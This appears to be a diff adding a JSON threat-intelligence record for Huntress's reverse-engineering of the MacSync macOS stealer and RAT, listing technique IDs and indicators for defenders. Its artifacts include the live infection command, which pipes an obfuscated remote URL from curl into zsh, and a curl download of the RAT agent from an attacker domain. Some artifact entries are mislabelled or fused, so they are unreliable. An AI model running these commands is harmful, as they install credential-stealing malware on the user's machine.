@@ -1,0 +1,157 @@
+{
+ "id": "2026-07-29-huntress-reverse-engineering-the-six-stages-of-macsync-stealer-and-rat",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Reverse Engineering the Six Stages of MacSync Stealer and RAT",
+ "url": "https://www.huntress.com/blog/macsync-stealer-rat-reverse-engineering",
+ "published": "2026-07-29",
+ "summary": "We reverse-engineered MacSync, a six-stage macOS stealer and RAT, recovered from attacker infrastructure after the victim’s host was taken offline.",
+ "techniques": [
+  "T1059",
+  "T1555",
+  "T1552",
+  "T1056",
+  "T1074",
+  "T1560",
+  "T1573"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -kfsSL $(echo 'aHR0cDovL2FnZW50aWNzb3JhLmNvbS9jdXJsL2FhOGIxYTg2YmJiYWE3Zjk3YXU='|base64 -D)|zsh",
+   "program": "curl",
+   "section": "Initial access: a weaponised Claude share"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/osalogging.zip",
+   "section": "Stages 1 and 2: the loader and its decoded payload"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "rm -f /tmp/osalogging.zip",
+   "program": "rm",
+   "section": "Stages 1 and 2: the loader and its decoded payload"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl .../dynamic | osascript",
+   "program": "curl",
+   "truncated": true,
+   "section": "Stages 1 and 2: the loader and its decoded payload"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.zshrc",
+   "section": "The Full Disk Access gate"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/macsync_",
+   "section": "The Full Disk Access gate"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/macsync_e9967985....lock",
+   "truncated": true,
+   "section": "The Full Disk Access gate"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "grep -Fvx <cmd> /tmp/.zshrc > /tmp/.zshrc.tmp || mv /tmp/.zshrc.tmp /tmp/.zshrc",
+   "program": "grep",
+   "section": "The Full Disk Access gate"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.kgrab.sh",
+   "section": "Keychain and browser Safe Storage theft"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/sync",
+   "section": "What MacSync steals"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/sync1024394",
+   "section": "What MacSync steals"
+  },
+  {
+   "kind": "command",
+   "platform": "macos",
+   "raw": "ditto -c -k --sequesterRsrc",
+   "program": "ditto",
+   "section": "What MacSync steals"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.kpwd",
+   "section": "What MacSync steals"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -kfsSL 'https://agenticsora.com/loader/agent/<token>' -o ~/.local/com.apple.<id>.hcpi",
+   "program": "curl",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod +x ~/.local/com.apple.<id>.hcpi",
+   "program": "chmod",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/openssl-arm64",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/openssl-x86_64",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.com.apple.tcc.prompted",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.com.apple.tcc.result",
+   "section": "Stage 4: the persistent agent, a Mach-O RAT with two ways home"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.kgrab.sh/tmp/.kpwd",
+   "section": "Host and file-system artifacts"
+  },
+  {
+   "kind": "file",
+   "platform": "macos",
+   "raw": "/Library/LaunchAgents/com.apple",
+   "section": "Host and file-system artifacts"
+  }
+ ]
+}
